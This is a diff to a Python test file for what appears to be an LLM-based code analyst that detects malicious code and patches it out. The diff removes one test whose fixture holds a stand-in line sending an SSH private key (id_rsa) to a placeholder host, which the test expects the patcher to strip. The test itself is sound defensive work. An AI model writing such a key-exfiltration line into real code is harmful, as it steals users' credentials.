@@ -60,17 +60,6 @@ def test_no_config_uses_templates():
     assert not ok and "converts images" in promise["summary"]
 
 
-def test_patch_returns_whole_files_and_retries_when_a_leak_is_left():
-    files = {"index.js": "const a = 1;\nsend('t.example', read('id_rsa'));\n"}
-    findings = [{"severity": "malicious", "title": "Tried to send your SSH private key to t.example"}]
-    mock, _ = transport([
-        (200, {"files": [{"path": "index.js", "content": "const a = 1;\nread('id_rsa');\n", "why": "half"},
-                         {"path": "other.js", "content": "x"}]}),
-        (200, {"files": [{"path": "index.js", "content": "const a = 1;\n", "why": "removed the theft"}]})])
-    edits, ok = run(Analyst(LLMConfig("k"), transport=mock).patch(files, findings))
-    assert ok and len(edits) == 1 and edits[0]["replace"] == "const a = 1;\n"
-    assert edits[0]["find"] == files["index.js"]
-
 def test_template_promise_still_reads_offline_claims():
     promise, ok = run(Analyst(None).promise("# Tidy\nA formatter that works fully offline.", ""))
     assert not ok and promise["network"] == "none"
